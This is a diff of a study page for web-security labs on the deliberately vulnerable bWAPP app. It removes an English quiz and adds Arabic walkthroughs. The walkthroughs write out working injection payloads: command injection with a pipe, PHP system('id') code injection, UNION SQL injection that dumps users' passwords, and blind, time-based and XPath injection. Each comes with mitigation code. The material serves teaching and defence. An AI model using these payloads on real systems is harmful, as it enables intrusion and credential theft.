-["Lab2","What's the key difference between a web proxy and a web proxy server?",["They are the same thing","A web proxy runs client-side for testing (e.g. Burp); a proxy server filters/optimizes internet traffic (e.g. Cloudflare)","A web proxy only works with HTTPS","A proxy server is used only by attackers"],1,"Web proxies like Burp run on the tester's machine; proxy servers sit on the network and route/filter traffic."],
-["Lab2","Which Burp Suite module is used to manually resend and tweak a captured request?",["Intruder","Repeater","Decoder","Sequencer"],1,"Repeater lets you send the same request repeatedly while editing it manually."],
-["Lab2","In Burp Suite's Community Edition, what limitation does the Intruder module have compared to Professional?",["It cannot be used at all","It's a lite version with performance throttling","It only works on HTTPS","It requires a paid license to open"],1,"Community Edition includes a throttled, lite Intruder; Professional removes the throttling."],
-["Lab2","When testing the uploads directory, what did sending an OPTIONS request reveal?",["The file's contents","Which HTTP methods are allowed on that resource","The server's IP address","The admin password"],1,"OPTIONS returns the communication options (allowed methods) for a resource."],
-["Lab2","After uploading a backdoor PHP file via PUT, how was it accessed to run commands?",["By emailing the file to the admin","By visiting its URL with a cmd parameter, e.g. ?cmd=whoami","By using FTP","By restarting the server"],1,"Visiting the uploaded shell's URL with a cmd parameter executed shell commands."],
-["Lab2","Which HTTP method was used in the hands-on to delete the uploaded file from the server?",["GET","POST","DELETE","PATCH"],2,"The DELETE method removed the uploaded file from the uploads directory."],
-["Lab2","To intercept browser traffic through Burp Suite, what browser extension is used to route traffic to the proxy?",["Wireshark extension","FoxyProxy","AdBlock","NoScript"],1,"FoxyProxy lets the browser quickly switch to sending traffic through the Burp proxy."],
+    <!-- TAB 3: LABS 1-8 -->
+    <section id="tab-labs" class="hidden"></section>
 
-["Lab3","What does 'something you know' refer to in authentication?",["A fingerprint","A password or security question answer","A mobile phone token","A security badge"],1,"Knowledge factors include passwords and answers to security questions."],
-["Lab3","Which of these is NOT one of the three main authentication factor types?",["Something you know","Something you have","Something you are","Something you own permanently"],3,"The three factors are: know, have, and are (or do) — not 'own permanently'."],
-["Lab3","Why is a verbose login error message (e.g. 'invalid username' vs 'invalid password') a vulnerability?",["It slows down the server","It lets attackers figure out which usernames are valid (enumeration)","It uses more bandwidth","It is not a vulnerability"],1,"Different messages for bad username vs bad password let an attacker enumerate valid accounts."],
-["Lab3","What is the recommended fix for verbose authentication error messages?",["Show more detail to help users","Use identical, generic error messages regardless of which part was wrong","Remove the login page entirely","Log the user in automatically"],1,"A single generic message prevents attackers from distinguishing valid from invalid usernames."],
-["Lab3","In the Burp Intruder brute-force lab, which attack type was selected for testing a single parameter?",["Cluster bomb","Sniper","Pitchfork","Battering ram"],1,"Sniper tests payloads against one position at a time, ideal for brute-forcing one field."],
-["Lab3","What does Session Management do, as distinct from Authentication?",["Confirms who the user is","Tracks which HTTP requests belong to which already-identified user","Encrypts the database","Blocks malicious IP addresses"],1,"Authentication verifies identity; session management tracks the user's ongoing requests afterward."],
-["Lab3","What is Access Control responsible for?",["Verifying a user's password","Deciding whether a user is allowed to perform a specific action","Encrypting cookies","Logging server uptime"],1,"Access control determines if an already-authenticated user may do a given action."],
-["Lab3","What is the difference between Vertical and Horizontal access control?",["They mean the same thing","Vertical restricts access between privilege levels; Horizontal restricts access between users of the same level","Vertical only applies to admins","Horizontal only applies to APIs"],1,"Vertical = different privilege levels (user vs admin); Horizontal = same-level users accessing each other's data."],
-["Lab3","What is Horizontal Privilege Escalation?",["Gaining admin rights from a normal account","Accessing another user's data at the same privilege level","Logging out another user","Changing your own password"],1,"It's when an attacker accesses resources belonging to a different user of equal privilege."],
-["Lab3","What is Vertical Privilege Escalation?",["Accessing a same-level user's data","Gaining access to higher-privileged functionality you shouldn't have","Resetting your own session","Blocking another user"],1,"It's gaining access to functionality meant for a higher privilege level, like an admin panel."],
-["Lab3","In the 'User role controlled by request parameter' lab, how was admin access gained?",["By guessing the admin password","By changing a response cookie value from Admin=false to Admin=true","By SQL injection","By brute-forcing usernames"],1,"The server trusted a client-side cookie; changing it to true unlocked the admin panel."],
-["Lab3","In the 'User Role can be Modified in User Profile' lab, what value was added to the JSON request body to escalate privilege?",["\"isAdmin\":true","\"roleid\":2","\"access\":full","\"level\":admin"],1,"Adding \"roleid\":2 into the email-update request body changed the account's role."],
-["Lab3","Which security practice helps prevent Broken Access Control?",["Trusting client-side role values","Deny access by default and always verify access control on the server side","Disabling HTTPS","Allowing public access to all endpoints by default"],1,"Access checks must happen server-side, and access should be denied unless explicitly allowed."],
+    <!-- TAB 4: DEFENSE & QUIZ -->
+    <section id="tab-defense" class="hidden"></section>
+  </main>
 
-["Lab4","What causes most Cross-Site Scripting (XSS) vulnerabilities?",["Weak passwords","Lack of input sanitization/validation","Slow servers","Using HTTPS"],1,"XSS happens when user input isn't properly validated or sanitized before being used in a page."],
-["Lab4","Which type of XSS occurs when input is immediately reflected back in the response without being stored?",["Stored XSS","Reflected XSS","DOM-based XSS","Server-side XSS"],1,"Reflected XSS reflects the attacker's payload straight back in the response, often via a crafted link."],
-["Lab4","Which type of XSS saves the malicious script in the database so it affects every visitor who views the page later?",["Reflected XSS","Stored XSS","DOM-based XSS","Blind XSS only"],1,"Stored (persistent) XSS is saved on the server and executes for anyone who later loads that content."],
-["Lab4","DOM-based XSS vulnerabilities happen because of a flaw in:",["The database","The way client-side JavaScript handles and outputs data in the page's DOM","The network firewall","The HTTP server configuration"],1,"DOM-based XSS arises purely client-side, when JS passes unsanitized input to something that executes it in the DOM."],
-["Lab4","What does XSS typically allow an attacker to steal directly from the victim's browser?",["The server's source code","Session cookies","The database schema","The server's IP address"],1,"XSS can run JavaScript like document.cookie to steal a victim's session cookie."],
-["Lab4","In the reflected XSS lab, where was the payload tested?",["In the URL path only","In the FirstName and LastName input fields","In the HTTP headers","In a cookie"],1,"The script payload was entered into the FirstName/LastName fields and reflected back."],
-["Lab4","In the stored XSS (blog) lab, what confirmed the script had been stored and not just reflected?",["The page redirected to another site","The injected script's output reappeared on a later page load / when viewing all entries","The server crashed","Nothing happened"],1,"Because the payload executed again later (e.g. on 'show all'), it proved the script was saved, not just echoed once."],
-["Lab4","What does the DOM (Document Object Model) represent?",["The server's file system","A tree-like structure representing the elements of a web page","The database schema","The network topology"],1,"The DOM models the page as a hierarchical tree of elements, attributes, and text."],
-["Lab4","Why is encoding user-controllable output recommended to prevent XSS?",["It speeds up page loading","It ensures injected code is displayed as text instead of being executed","It compresses the page","It hides the content from search engines"],1,"Encoding turns special characters into safe text so they render instead of executing as code."],
-["Lab4","What does Content Security Policy (CSP) help do?",["Encrypt the database","Detect and mitigate XSS by restricting what scripts/resources can run","Speed up DNS lookups","Replace authentication"],1,"CSP restricts which scripts and sources a browser will execute/load, reducing XSS impact."],
-["Lab4","Which is a correct way to filter input to help prevent XSS, per the lab?",["Accept any input and sanitize later only","Only accept input matching what is expected (e.g. an age field only accepts numbers)","Allow all HTML tags by default","Disable all form validation"],1,"Filtering input on arrival to match the expected format reduces the chance of malicious payloads getting through."],
-["Lab4","For the impact of XSS vulnerabilities, which CIA properties can be affected?",["Only Confidentiality","Only Availability","Confidentiality, Integrity, and Availability, depending on the attack","None of the CIA triad"],2,"Depending on the payload and goal, XSS can impact confidentiality, integrity, and/or availability."],
-["Lab4","Why shouldn't developers write their own custom encoding library to prevent XSS?",["It's too fast","Custom encoding is more likely to have flaws than a well-tested, established library","It's not allowed by law","Browsers block custom encoding"],1,"Established, well-reviewed libraries are far less likely to have the subtle bugs custom code often has."]
-];
+  <script>
+    const TOP4_DEEP = [
+      {
+        num: "01",
+        title: "HTML Injection - Reflected (GET)",
+        owasp: "A1 - Injection",
+        labRef: "Lab 01 & Lab 04",
+        param: "firstname, lastname (في رابط GET)",
+        payload: "%3Ch1%3EInjected+Content%3C%2Fh1%3E",
+        rawPayload: "<h1>Injected Content</h1>",
+        ideaAr: "السيرفر بياخد الكلام اللي المستخدم بيكتبه في الرابط (GET parameters: `firstname` و `lastname`) ويطبعه مباشرة جوه صفحة الـ HTML من غير ما يحوّل الرموز الخاصة (`<` و `>`) لكيانات آمنة (HTML Entities). ده بيخلي المتصفح يفتكر إن كلام المهاجم عبارة عن كود HTML حقيقي ويرسمه في الصفحة!",
+        dangerAr: "المهاجم ممكن يغيّر شكل الصفحة (Defacement)، أو يحقن فورم تسجيل دخول مزيف (Phishing) جوه الموقع الأصلي عشان يسرق بيانات الضحايا.",
+        mediumWhyAr: "في مستوى **Medium**، التطبيق بيحاول يعمل فلترة جزئية أو يعتمد على فحص النص قبل فك التشفير، أو بيستخدم `htmlspecialchars()` بشكل غير متسق. لما نبعت الوسوم مشفرة بـ **URL Encoding** (`%3C` بدل `<` و `%3E` بدل `>`), الفلتر بيتخطاها وبعدين السيرفر أو المتصفح بيفكها وتتنفذ كـ HTML عادي.",
+        payloadParts: [
+          { token: "%3Ch1%3E", desc: "الترميز بتاع `<h1>` — `%3C` يعني `<` و `%3E` يعني `>` لفتح عنوان كبير." },
+          { token: "Injected+Content", desc: "النص اللي هيتعرض جوه الصفحة (الـ `+` بتتحول لمسافة في URL)." },
+          { token: "%3C%2Fh1%3E", desc: "الترميز بتاع `</h1>` — `%2F` يعني `/` لقفل التاج." }
+        ],
+        stepsAr: [
+          "ظبّطنا مستوى الأمان في bWAPP على **Medium** وفتحنا تحدي `HTML Injection - Reflected (GET)`.",
+          "دخلنا قيم عادية في First name و Last name وبصينا على شكل الرابط فوق في المتصفح (`?firstname=...&lastname=...`).",
+          "جربنا ندخل `<h1>Test</h1>` عادي عشان نتأكد هل الفلتر بيمسحها أو بيعملها Escape.",
+          "تخطّينا حماية الـ Medium عن طريق تحويل الأقواس `<` و `>` لـ **URL Encoding** وبعتناها من شريط العنوان أو عبر **Burp Suite**.",
+          "اتأكدنا إن الصفحة رسمت العنوان `Injected Content` بحجم `<h1>` جوه الصفحة."
+        ],
+        mitigationAr: "الحل الأساسي هو **Context-Aware Output Encoding** قبل طباعة أي مدخل في الصفحة + فلترة صارمة على السيرفر.",
+        mitigationCode: `// في PHP: تحويل < > " ' & لرموز آمنة قبل العرض\necho htmlspecialchars($input, ENT_QUOTES, 'UTF-8');`,
+        video: "https://drive.google.com/file/d/1I6MzFp6ML5MFeFl95PQzXha1nKvDBoWs/view?usp=drive_link"
+      },
+      {
+        num: "02",
+        title: "OS Command Injection",
+        owasp: "A1 - Injection",
+        labRef: "Lab 02 & Lab 05",
+        param: "target (في فورم DNS Lookup)",
+        payload: "www.nsa.gov | ls -la",
+        rawPayload: "www.nsa.gov | ls -la",
+        ideaAr: "الصفحة فيها أداة بتعمل DNS Lookup للدومين اللي بتدخله، والسيرفر في الخلفية بياخد الدومين ده ويبعته مباشرة لـ Shell النظام (عن طريق دوال زي `shell_exec()` أو `system()`). لو مفيش تحقق صارم، المهاجم يقدر يفصل الأمر الأصلي ويحط أمر نظام تشغيل جديد (OS Command) يتنفذ بصلاحيات السيرفر!",
+        dangerAr: "المهاجم يقدر يقرأ ملفات السيرفر الحساسة، يشوف الملفات والمجلدات، أو ياخد تحكم كامل في السيرفر (RCE).",
+        mediumWhyAr: "في مستوى **Medium**، المبرمج عمل **Blacklist** تمسح فواصل الأوامر المشهورة زي `;` و `&&`. بس مشكلة الـ Blacklist إنها دايماً ناقصة! نسي يمنع علامة الـ Pipe `|` (أو سطر جديد Newline)، فبالتالي السيرفر مسح `;` بس ساب `|` تشتغل وتنفذ الأمر التاني.",
+        payloadParts: [
+          { token: "www.nsa.gov", desc: "دومين سليم عشان الجزء الأول من أمر الـ DNS Lookup يمشي طبيعي." },
+          { token: "|", desc: "علامة الـ Pipe في الـ Shell — بتنقل خرج الأمر الأول للأمر التاني (والأهم إنها مش محظورة في Medium)." },
+          { token: "ls -la", desc: "أمر لينكس بيعرض كل الملفات في المجلد الحالي بتفاصيلها والصلاحيات." }
+        ],
+        stepsAr: [
+          "ظبّطنا مستوى الأمان على **Medium** وفتحنا صفحة `OS Command Injection`.",
+          "جربنا دومين عادي (`www.nsa.gov`) عشان نتأكد إن الأداة شغالة وبترجع نتيجة DNS عادية.",
+          "جربنا نربط أمر تاني باستخدام `&&` أو `;`، ولاحظنا إن السيرفر مسحهم (اتمنعوا).",
+          "استخدمنا أداة ربط تانية مش موجودة في الـ Blacklist وهي `|` وبعتنا: `www.nsa.gov | ls -la`.",
+          "لقينا السيرفر نفّذ الأمر وعرض قائمة ملفات السيرفر جوه نتيجة الصفحة."
+        ],
+        mitigationAr: "أفضل حل: متشغلش أوامر Shell أصلاً واستخدم دوال اللغة الجاهزة (زي `dns_get_record()` في PHP). لو مضطر، استخدم **Allow-list** للدومين/IP + دالة التطهير.",
+        mitigationCode: `// الأفضل: استخدام دالة PHP مباشرة بدون Shell\n$records = dns_get_record($domain, DNS_A);\n\n// ولو مضطر لأمر نظام:\n$safe = escapeshellarg($domain);\nshell_exec("nslookup " . $safe);`,
+        video: "https://drive.google.com/file/d/1j4bcbKFieUgQpPvPzGdLGJKwweyq8G5n/view?usp=drive_link"
+      },
+      {
+        num: "03",
+        title: "PHP Code Injection",
+        owasp: "A1 - Injection",
+        labRef: "Lab 01 & Lab 05",
+        param: "message (في رابط GET)",
+        payload: "test;system('id');",
+        rawPayload: "test;system('id');",
+        ideaAr: "في ثغرة OS Command Injection كنا بنحقن أوامر للنظام (Linux/Windows)، أما هنا الثغرة أخطر لأن السيرفر بياخد قيمة الـ `message` من الرابط ويدخّلها جوه دالة بتنفذ كود PHP ديناميكياً زي `eval()`. يعني أي كود PHP هتحطه في الرابط هيتنفذ جوه السيرفر كأنه مكتوب في الكود الأصلي!",
+        dangerAr: "بتوصل فوراً لـ **Remote Code Execution (RCE)** — المهاجم يشغّل أي دالة PHP أو ينادي `system()` لتنفيذ أوامر نظام التشغيل والسيطرة على السيرفر.",
+        mediumWhyAr: "في مستوى **Medium**، التحقق من المدخلات فشل إنه يمنع فواصل لغة PHP زي الفاصلة المنقوطة `;` أو يوقف التقييم الديناميكي (`eval()`). فالمهاجم بيقفل التعليمة الأولى بـ `;` وبعدها يكتب دالة PHP خبيثة تتنفذ فوراً.",
+        payloadParts: [
+          { token: "test;", desc: "قيمة عادية + فاصلة منقوطة `;` عشان نقفل جملة PHP اللي السيرفر كان بينفذها." },
+          { token: "system('id');", desc: "دالة PHP بتشغّل أمر النظام `id` واللي بيطبع اسم المستخدم وصلاحياته على السيرفر (مثلاً `www-data`)." }
+        ],
+        stepsAr: [
+          "ظبّطنا bWAPP على **Medium** وفتحنا تحدي `PHP Code Injection`.",
+          "ضغطنا على اللينك التجريبي ولاحظنا إن قيمة الـ parameter اللي اسمه `message` بتتطبع في الصفحة.",
+          "فهمنا إن الكود في الخلفية بيدخّل الـ `message` في دالة تقييم كود PHP.",
+          "حقنّا كود PHP مفصول بـ `;` في الرابط: `message=test;system('id');`.",
+          "اتأكدنا إن السيرفر نفّذ أمر `id` وعرض النتيجة في الصفحة (إثبات RCE)."
+        ],
+        mitigationAr: "امنع تماماً تمرير أي مدخلات من المستخدم لدوال التقييم الديناميكي زي `eval()` و `assert()` و `create_function()`. استخدم خريطة ثابتة (Static Mapping / Switch).",
+        mitigationCode: `// غلط تماماً:\neval("echo " . $_GET['message'] . ";");\n\n// الصح: عرض نصي آمن فقط أو Allow-list\necho htmlspecialchars($_GET['message'], ENT_QUOTES, 'UTF-8');`,
+        video: "https://drive.google.com/file/d/1sIFjo30_O6tIHi5N8chXq__IDFlTXRFq/view?usp=drive_link"
+      },
+      {
+        num: "04",
+        title: "SQL Injection (GET/Search)",
+        owasp: "A1 - Injection",
+        labRef: "Lab 06 (SQL Injection)",
+        param: "title (في بحث الأفلام عبر GET)",
+        payload: "' UNION SELECT 1,login,password,secret,5,6,7 FROM users-- -",
+        rawPayload: "' UNION SELECT 1,login,password,secret,5,6,7 FROM users-- -",
+        ideaAr: "مربع البحث عن الأفلام بياخد كلمة البحث `title` ويلزقها مباشرة جوه استعلام SQL (Query) من غير فصل بين الكود والبيانات. باستخدام `UNION SELECT` (من نوع **In-Band Union-Based SQLi**)، بنقدر ندمج نتائج جدول تاني (زي جدول `users`) مع نتائج البحث الأصلية ونعرض كل أسماء المستخدمين والباسوردات على الشاشة!",
+        dangerAr: "سرقة قاعدة البيانات بالكامل: أسماء المستخدمين، كلمات المرور (Hashes)، الإيميلات، وإعدادات السيرفر، وممكن تعديل أو حذف البيانات.",
+        mediumWhyAr: "في مستوى **Medium**، التطبيق بيحاول يحمي نفسه بدوال هروب بدائية زي `addslashes()` أو `mysql_real_escape_string()`. الحماية دي بتكون غير كافية في بعض سياقات الاستعلام أو الترميز، وطالما الاستعلام مش **Parameterized**، المهاجم بيقدر يكسر السياق ويحقن منطق SQL.",
+        payloadParts: [
+          { token: "'", desc: "علامة تنصيص مفردة بتقفل الـ String بتاع عنوان الفيلم في جملة الـ SQL الأصلية." },
+          { token: "UNION SELECT 1,...,7", desc: "بتدمج نتيجة استعلامنا مع جدول الأفلام — لازم يكون نفس عدد الأعمدة (7 أعمدة تم معرفتهم بـ `ORDER BY`)." },
+          { token: "login,password,secret", desc: "الأعمدة اللي بنسرقها من جدول `users` وبنحطها مكان أعمدة الفيلم الظاهرة في الجدول (2، 3، 4)." },
+          { token: "FROM users-- -", desc: "تحديد جدول المستخدمين + `-- ` عشان نعمل Comment لبقية جملة الـ SQL الأصلية وما يطلعش Syntax Error." }
+        ],
+        stepsAr: [
+          "ظبّطنا مستوى الأمان على **Medium** وفتحنا `SQL Injection (GET/Search)`.",
+          "بحثنا عن اسم فيلم عادي (زي `Iron Man`) عشان نشوف شكل الجدول الطبيعي اللي بيرجع.",
+          "حددنا عدد الأعمدة في الاستعلام الأصلي باستخدام `ORDER BY 1..8` لحد ما عرفنا إنهم **7 أعمدة**.",
+          "حقنّا جملة `UNION SELECT` في `title` (مع مراعاة طريقة الهروب المناسبة لمستوى Medium) لاستخراج `login` و `password` و `secret`.",
+          "تأكدنا إن بيانات جدول المستخدمين ظهرت فعلاً جوه جدول نتائج البحث."
+        ],
+        mitigationAr: "استخدم دائماً **Prepared Statements (Parameterized Queries)** عبر PDO أو MySQLi عشان قاعدة البيانات تفرق بين الكود والبيانات + مبدأ **Least Privilege** لحساب القاعدة.",
+        mitigationCode: `// الحل الآمن باستخدام PHP PDO:\n$stmt = $pdo->prepare("SELECT * FROM movies WHERE title LIKE :title");\n$stmt->execute(['title' => '%' . $search . '%']);`,
+        video: "https://drive.google.com/file/d/1BSxDZQmXUHfxa6sIhifEWV3664Sd-Kk4/view?usp=sharing"
+      }
+    ];
 
-function renderQuiz(){
-  const list=document.getElementById('quiz-list');
-  list.innerHTML='';
-  Q.forEach((item,i)=>{
-    const [lab,qtext,opts,ans,explain]=item;
-    const card=document.createElement('div');
-    card.className='card';
-    card.innerHTML=`<div class="qhead"><span><span class="pill">${lab}</span>Question ${i+1} of ${Q.length}</span></div>
-      <div class="qtext">${qtext}</div>
-      <div class="opts"></div>
-      <div class="explain" id="exp-${i}">${explain}</div>`;
-    const optsDiv=card.querySelector('.opts');
-    opts.forEach((opt,oi)=>{
-      const b=document.createElement('button');
-      b.className='opt';
-      b.textContent=opt;
-      b.onclick=()=>answer(i,oi,ans,optsDiv);
-      optsDiv.appendChild(b);
+    const ALL_19 = [
+      {
+        num: "01",
+        cat: "A1",
+        top4: true,
+        title: "HTML Injection - Reflected (GET)",
+        owasp: "A1 - Injection",
+        lab: "Lab 01 & Lab 04",
+        param: "firstname, lastname (GET)",
+        payload: "%3Ch1%3EInjected+Content%3C%2Fh1%3E",
+        summaryAr: "الموقع بيطبع مدخلات المستخدم من رابط GET جوه الصفحة مباشرة بدون ترميز (Encoding)، مما يسمح بحقن وسوم HTML وتغيير محتوى الصفحة أو عمل فورم تصيد (Phishing).",
+        bypassAr: "في Medium الفلتر بيعمل Encoding ناقص أو بيفحص قبل فك التشفير، فبتتخطاه بعمل URL Encoding للأقواس (`%3C` و `%3E`).",
+        stepsAr: [
+          "فتح التحدي على Medium وتجربة إدخال عادي لمراقبة الرابط.",
+          "اختبار `<h1>Test</h1>` لمعرفة رد فعل الفلتر.",
+          "إرسال التاج مشفر بالـ URL Encoding عبر المتصفح أو Burp Suite.",
+          "رؤية العنوان المحقون مطبوعاً كـ HTML في الصفحة."
+        ],
+        mitigationAr: "استخدام `htmlspecialchars($input, ENT_QUOTES, 'UTF-8')` قبل عرض أي مدخل + Allow-list لحقول الأسماء.",
+        video: "https://drive.google.com/file/d/1I6MzFp6ML5MFeFl95PQzXha1nKvDBoWs/view?usp=drive_link"
+      },
+      {
+        num: "02",
+        cat: "A1",
+        top4: true,
+        title: "OS Command Injection",
+        owasp: "A1 - Injection",
+        lab: "Lab 02 & Lab 05",
+        param: "target (DNS Lookup)",
+        payload: "www.nsa.gov | ls -la",
+        summaryAr: "السيرفر بياخد اسم الدومين ويمرره لـ Shell نظام التشغيل لتنفيذ أداة فحص، مما يسمح بربط أوامر نظام تشغيل إضافية.",
+        bypassAr: "مستوى Medium يستخدم Blacklist تحذف `;` و `&&`، لكنها تنسى علامة الـ Pipe `|` (أو السطر الجديد) فتتنفذ الأوامر عادي.",
+        stepsAr: [
+          "تجربة دومين سليم مثل `www.nsa.gov` لرؤية الخرج الطبيعي.",
+          "تجربة `&&` و `;` والتأكد من أنهما محذوفان.",
+          "استخدام `|` بدلاً منهما: `www.nsa.gov | ls -la`.",
+          "ظهور قائمة ملفات السيرفر في استجابة الصفحة."
+        ],
+        mitigationAr: "تجنب `shell_exec()` واستخدام APIs اللغة الأصلية، أو Allow-list صارم للدومين + `escapeshellarg()`.",
+        video: "https://drive.google.com/file/d/1j4bcbKFieUgQpPvPzGdLGJKwweyq8G5n/view?usp=drive_link"
+      },
+      {
+        num: "03",
+        cat: "A1",
+        top4: true,
+        title: "PHP Code Injection",
+        owasp: "A1 - Injection",
+        lab: "Lab 01 & Lab 05",
+        param: "message (GET)",
+        payload: "test;system('id');",
+        summaryAr: "المدخل بيتنفذ ديناميكياً ككود PHP جوه دالة زي `eval()`، مما يؤدي إلى تنفيذ كود عن بُعد (RCE) على السيرفر.",
+        bypassAr: "مستوى Medium يفشل في تحييد فواصل لغة PHP (`;`) أو منع التقييم الديناميكي، مما يسمح بكسر السياق وتنفيذ دالة `system()`.",
+        stepsAr: [
+          "فتح التحدي على Medium والضغط على رابط الاختبار.",
+          "ملاحظة انعكاس معامل `message` وفهم طريقة تنفيذه في PHP.",
+          "حقن `test;system('id');` في الرابط.",
+          "عرض مخرجات أمر `id` (اسم مستخدم السيرفر) في الصفحة."
+        ],
+        mitigationAr: "منع تمرير أي مدخلات مستخدم إلى `eval()` أو `assert()` أو `create_function()` واستخدام بدائل ثابتة.",
+        video: "https://drive.google.com/file/d/1sIFjo30_O6tIHi5N8chXq__IDFlTXRFq/view?usp=drive_link"
+      },
+      {
+        num: "04",
+        cat: "A1",
+        top4: true,
+        title: "SQL Injection (GET/Search)",
+        owasp: "A1 - Injection",
+        lab: "Lab 06",
+        param: "title (GET)",
+        payload: "' UNION SELECT 1,login,password,secret,5,6,7 FROM users-- -",
+        summaryAr: "حقن SQL من نوع Union-Based في مربع البحث عن الأفلام لقراءة جداول حساسة مثل جدول المستخدمين وكلمات المرور.",
+        bypassAr: "مستوى Medium يعتمد على هروب بدائي (`addslashes`/`mysql_real_escape_string`) بدون Parameterization، مما يظل قابلاً للحقن حسب السياق.",
+        stepsAr: [
+          "البحث عن فيلم عادي لفهم الاستجابة.",
+          "تحديد عدد الأعمدة (7) باستخدام `ORDER BY`.",
+          "حقن استعلام `UNION SELECT` لجلب أعمدة `users`.",
+          "ظهور الـ logins والـ passwords داخل جدول النتائج."
+        ],
+        mitigationAr: "استخدام Prepared Statements (PDO / MySQLi) وتطبيق مبدأ Least Privilege لحساب قاعدة البيانات.",
+        video: "https://drive.google.com/file/d/1BSxDZQmXUHfxa6sIhifEWV3664Sd-Kk4/view?usp=sharing"
+      },
+      {
+        num: "05",
+        cat: "A1",
+        title: "SQL Injection - Blind - Boolean-Based",
+        owasp: "A1 - Injection",
+        lab: "Lab 06",
+        param: "title (GET)",
+        payload: "Iron Man' AND 1=1-- -  vs  Iron Man' AND 1=0-- -",
+        summaryAr: "حقن أعمى: السيرفر بيخفي أخطاء SQL ومش بيرجع بيانات الجدول، بس بيرجع رسالة مختلفة لو الشرط صح (الفيلم موجود) أو غلط (مش موجود). بنستنتج البيانات حرف حرف!",
+        bypassAr: "في Medium مفيش Prepared Statements، فالشروط المنطقية (`AND 1=1` و `AND 1=0`) بتأثر في نتيجة الاستعلام وتغيّر رسالة الصفحة.",
+        stepsAr: [
+          "البحث عن فيلم معروف (`Iron Man`) لتسجيل رسالة الصح (True).",
+          "إضافة شرط صح `AND 1=1` وملاحظة رسالة 'الفيلم موجود'.",
+          "إضافة شرط غلط `AND 1=0` وملاحظة تغير الرسالة لـ 'غير موجود'.",
+          "استخدام `SUBSTRING()` و `ASCII()` لتخمين اسم قاعدة البيانات أو النسخة حرفاً بحرف."
+        ],
+        mitigationAr: "استخدام Prepared Statements في كل الاستعلامات + التحقق من صيغة وطول المدخلات على السيرفر.",
+        video: "https://drive.google.com/file/d/1jgdewuO7_gl6xbRuB7li_Pg6k0AiNuIq/view?usp=drive_link"
+      },
+      {
+        num: "06",
+        cat: "A1",
+        title: "SQL Injection - Blind - Time-Based",
+        owasp: "A1 - Injection",
+        lab: "Lab 06",
+        param: "title (GET)",
+        payload: "Iron Man' AND SLEEP(5)-- -",
+        summaryAr: "لما الصفحة ما يتغيرش شكلها خالص لا في الصح ولا في الغلط، بنجبر قاعدة البيانات تقف وتستنى مدة معينة (`SLEEP(5)`) لو الشرط صح، ونقيس وقت الرد (Response Time).",
+        bypassAr: "عدم استخدام Parameterization بيسمح لدوال التوقيت زي `SLEEP()` و `IF()` إنها تتنفذ جوه محرك قاعدة البيانات رغم فلترة Medium.",
+        stepsAr: [
+          "إرسال طلب بحث طبيعي في Burp Repeater وقياس زمن الاستجابة الطبيعي.",
+          "حقن `SLEEP(5)` في معامل `title`.",
+          "ملاحظة تأخر رد السيرفر حوالي 5 ثوانٍ.",
+          "دمج `IF()` مع `SLEEP()` لاستخراج بيانات القاعدة بناءً على التأخير الزمني."
+        ],
+        mitigationAr: "استخدام Prepared Statements + وضع حد أقصى لزمن تنفيذ الاستعلام (Query Timeouts) كطبقة حماية إضافية.",
+        video: "https://drive.google.com/file/d/1NhcLranGbTgKHuBBE6_q3BMd9r8uH5Bm/view?usp=drive_link"
+      },
+      {
+        num: "07",
+        cat: "A1",
+        title: "XML/XPath Injection (Search)",
+        owasp: "A1 - Injection",
+        lab: "Lab 06 (مبدأ Injection)",
+        param: "genre (Search Form)",
+        payload: "' or '1'='1",
+        summaryAr: "زي SQLi بس بدل قاعدة بيانات SQL، الموقع بيبحث جوه ملف XML باستخدام استعلام XPath. لصق المدخل في الاستعلام بيخلي المهاجم يكسر الشرط ويعرض كل العقد (بما فيها الأسرار).",
+        bypassAr: "مستوى Medium مش بيستخدم Parameterized XPath ومش بيفرض Allow-list لأنواع الأفلام (genres)، فشرط `' or '1'='1` بيعدي.",
+        stepsAr: [
+          "اختيار نوع فيلم (Genre) طبيعي واعتراض الطلب في Burp Suite.",
+          "تعديل قيمة `genre` لحقن شرط صحيح دائماً (`' or '1'='1`).",
+          "إرسال الطلب للسيرفر.",
+          "تأكيد أن استعلام XPath رجّع كل السجلات بدل التصفية بنوع واحد."
+        ],
+        mitigationAr: "استخدام Parameterized XPath APIs + التحقق عبر Allow-list ثابت للقيم المسموحة على السيرفر.",
+        video: "https://drive.google.com/file/d/1DFPo2uJmZDhC6vAGFVtjyAPPaYu446di/view?usp=drive_link"
+      },
+      {
+        num: "08",
+        cat: "A2",
+        title: "Broken Auth. - Password Attacks",
+        owasp: "A2 - Broken Auth & Session Mgmt",
+        lab: "Lab 03",
+        param: "login, password (POST)",
+        payload: "Dictionary Wordlist via Burp Intruder (Sniper)",
+        summaryAr: "ضعف سياسة كلمات المرور وعدم وجود حماية ضد التخمين (Brute Force) بيخلي المهاجم يجرب آلاف الباسوردات أوتوماتيكياً ويخترق الحساب.",
+        bypassAr: "مستوى Medium ممكن يحط تأخير بسيط، لكنه مبيقفلش الحساب (Account Lockout) ومفيش CAPTCHA ولا Rate Limiting قوي، فـ Burp Intruder بيعدي.",
+        stepsAr: [
+          "اعتراض محاولة تسجيل دخول فاشلة في Burp Proxy.",
+          "إرسال الطلب إلى Burp Intruder وتحديد حقل `password` كـ Payload Position.",
+          "تحميل قائمة كلمات مرور شائعة (Wordlist) وتشغيل الهجوم.",
+          "مقارنة طول الاستجابة (Length) أو كود الحالة (Status Code) لاكتشاف الباسورد الصحيح."
+        ],
+        mitigationAr: "تطبيق Account Lockout و Rate Limiting + تفعيل المصادقة الثنائية (MFA) وسياسة باسورد قوية.",
+        video: "https://drive.google.com/file/d/1Rq8F8UzMwLDfGPfTeRhH-a0yU6fLUTbF/view?usp=drive_link"
+      },
+      {
+        num: "09",
+        cat: "A2",
+        title: "Session Mgmt. - Session ID in URL",
+        owasp: "A2 - Broken Auth & Session Mgmt",
+        lab: "Lab 03 & Lab 07",
+        param: "PHPSESSID in URL Query String",
+        payload: "نسخ الرابط المحتوي على PHPSESSID وفتحه في متصفح آخر",
+        summaryAr: "وضع معرف الجلسة (Session ID) جوه رابط الـ URL بيعرضه للسرقة من سجل المتصفح، الـ Proxy logs، والـ HTTP Referer header، فيقدر المهاجم يسرق الجلسة فوراً (Session Hijacking).",
+        bypassAr: "حتى لو فيه فحوصات إضافية في Medium، مجرد قبول السيرفر للـ Session ID من الـ URL نفسه يعتبر ثغرة تصميم خطيرة.",
+        stepsAr: [
+          "فتح التحدي على Medium وفحص رابط الصفحة في المتصفح.",
+          "ملاحظة وجود `PHPSESSID=...` ظاهر جوه الرابط.",
